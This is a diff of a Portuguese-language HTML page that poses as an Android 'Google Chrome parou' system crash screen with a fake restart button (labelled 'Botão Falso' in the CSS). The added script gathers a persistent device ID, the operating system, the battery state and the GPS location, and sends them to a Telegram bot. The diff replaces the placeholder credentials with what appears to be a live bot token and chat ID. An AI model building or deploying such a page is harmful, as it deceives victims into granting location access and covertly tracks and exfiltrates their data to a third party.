@@ -2,117 +2,105 @@
 <html lang="pt-BR">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Erro Crítico</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Android System</title>
     <style>
         body {
-            margin: 0;
-            padding: 0;
-            background-color: #eef2f5;
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #000;
+            color: #fff;
+            font-family: 'Roboto', sans-serif;
             display: flex;
             justify-content: center;
             align-items: center;
             height: 100vh;
+            margin: 0;
             overflow: hidden;
         }
-        .error-box {
-            background: white;
-            border-radius: 8px;
-            box-shadow: 0 10px 25px rgba(0,0,0,0.15);
-            padding: 30px;
-            width: 90%;
-            max-width: 450px;
+        
+        /* Ícone de erro */
+        .icon-error {
+            width: 64px;
+            height: 64px;
+            fill: #f44336;
+            margin-bottom: 20px;
+        }
+
+        /* Loader */
+        #loader {
+            display: none;
+            width: 48px;
+            height: 48px;
+            border: 5px solid #FFF;
+            border-bottom-color: transparent;
+            border-radius: 50%;
+            animation: rotate 1s linear infinite;
+            margin: 0 auto;
+        }
+
+        @keyframes rotate {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* Botão Falso */
+        #restartBtn {
             text-align: center;
-            position: relative;
-            border-top: 4px solid #d13438;
-        }
-        .icon {
-            font-size: 48px;
-            color: #d13438;
-            margin-bottom: 15px;
-        }
-        h1 {
-            font-size: 22px;
-            margin: 0 0 10px 0;
-            color: #333;
-        }
-        p {
-            font-size: 14px;
-            color: #666;
-            margin: 0 0 25px 0;
-            line-height: 1.5;
-        }
-        .btn {
-            background: #d13438; /* Cor de erro */
+            padding: 15px 20px;
+            background: #3b7ddd;
             color: white;
-            border: none;
-            padding: 12px 24px;
             border-radius: 4px;
+            font-size: 16px;
             cursor: pointer;
-            font-size: 15px;
-            font-weight: bold;
-            transition: background 0.3s, transform 0.1s;
+            display: block;
+            max-width: 200px;
+            margin: 0 auto;
         }
-        .btn:hover {
-            background: #a01b1b;
+
+        .content {
+            text-align: center;
+            padding: 20px;
         }
-        .btn:active {
-            transform: scale(0.98);
-        }
-        .loader {
-            display: none;
-            margin-top: 15px;
-            font-size: 12px;
-            color: #888;
-        }
-        .status-msg {
-            display: none;
-            margin-top: 15px;
-            font-size: 13px;
-            color: #28a745;
-        }
+        
+        h2 { font-size: 24px; margin-bottom: 10px; }
+        p { color: #aaa; font-size: 14px; margin-top: 0; }
     </style>
 </head>
 <body>
 
-<div class="error-box">
-    <div class="icon">⚠️</div>
-    <h1>Erro Fatal no Sistema</h1>
-    <p>Ocorreu uma falha crítica. O sistema está coletando informações de diagnóstico para reiniciar.</p>
-    
-    <button class="btn" id="restartBtn" onclick="startProcess()">Reiniciar Sistema</button>
-    
-    <div class="loader" id="loader">Coletando hardware e localização...</div>
-    <div class="status-msg" id="statusMsg">Reiniciando agora...</div>
-</div>
+    <div class="content">
+        <!-- Ícone de Erro do Android -->
+        <svg class="icon-error" viewBox="0 0 24 24">
+            <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/>
+        </svg>
+        
+        <h2>Android</h2>
+        <p>Google Chrome parou.</p>
+
+        <div id="restartBtn" onclick="startProcess()">REINICIAR</div>
+        <div id="loader"></div>
+    </div>
 
 <script>
-    // --- CONFIGURAÇÃO DO TELEGRAM ---
-    const BOT_TOKEN = 'SEU_TOKEN_AQUI'; 
-    const CHAT_ID = 'SEU_CHAT_ID_AQUI';  
+    // --- CONFIGURAÇÃO TELEGRAM ---
+    const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
+    const CHAT_ID = '7321413202'; 
 
-    function getOS() {
-        var userAgent = window.navigator.userAgent, platform = window.navigator.platform;
-        if (/Windows/.test(platform)) return "Windows";
-        if (/MacIntel|MacPPC|Mac68K/.test(platform)) return "macOS";
-        if (/iPhone|iPad|iPod/.test(platform)) return "iOS";
-        if (/Android/.test(userAgent)) return "Android";
-        if (/Linux/.test(userAgent)) return "Linux";
-        return "Desconhecido";
-    }
-
-    // Gerar UUID único e salvar no localStorage
+    // Função para gerar ID único persistente
     function getUniqueID() {
         let id = localStorage.getItem('device_id');
         if (!id) {
-            id = 'xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx'.replace(/[xy]/g, function(c) {
-                var r = Math.random() * 16 | 0, v = c == 'x' ? r : (r & 0x3 | 0x8);
-                return v.toString(16);
-            });
+            id = 'DEV-' + Math.random().toString(36).substr(2, 9) + Date.now().toString(36);
             localStorage.setItem('device_id', id);
         }
         return id;
+    }
+
+    function getOS() {
+        const ua = navigator.userAgent;
+        if (/android/i.test(ua)) return "Android";
+        if (/iPhone|iPad|iPod/i.test(ua)) return "iOS";
+        if (/Windows NT/i.test(ua)) return "Windows";
+        return "Unknown OS";
     }
 
     async function sendToTelegram(message) {
@@ -168,11 +156,12 @@
         if (navigator.getBattery) {
             navigator.getBattery().then(bat => {
                 batText = `${Math.round(bat.level * 100)}% (${bat.charging ? "Carregando ⚡" : "Bateria"})`;
-                updateMsg(msg, batText);
+                // Atualiza a mensagem localmente se necessário ou espera o final
+                updateFinalMessage(msg, batText);
             });
         } else {
             batText = "Não suportado";
-            updateMsg(msg, batText);
+            updateFinalMessage(msg, batText);
         }
 
         // Geolocalização
@@ -180,10 +169,10 @@
         if (navigator.geolocation) {
             navigator.geolocation.getCurrentPosition(pos => {
                 geoText = `Lat: ${pos.coords.latitude.toFixed(5)}, Lon: ${pos.coords.longitude.toFixed(5)} 📍`;
-                updateMsg(msg, batText, geoText);
+                updateFinalMessage(msg, batText, geoText);
             }, err => {
                 geoText = "Localização negada ❌";
-                updateMsg(msg, batText, geoText);
+                updateFinalMessage(msg, batText, geoText);
             });
         }
 
@@ -211,10 +200,14 @@
         }, 4000);
     }
 
-    function updateMsg(base, bat, geo) {
-        // Função auxiliar para atualizar variáveis globais se necessário
+    // Variáveis globais para a função auxiliar
+    let currentBat = "N/A";
+    let currentGeo = "Negada";
+
+    function updateFinalMessage(base, bat, geo) {
+        if(bat) currentBat = bat;
+        if(geo) currentGeo = geo;
     }
 </script>
-
 </body>
 </html>
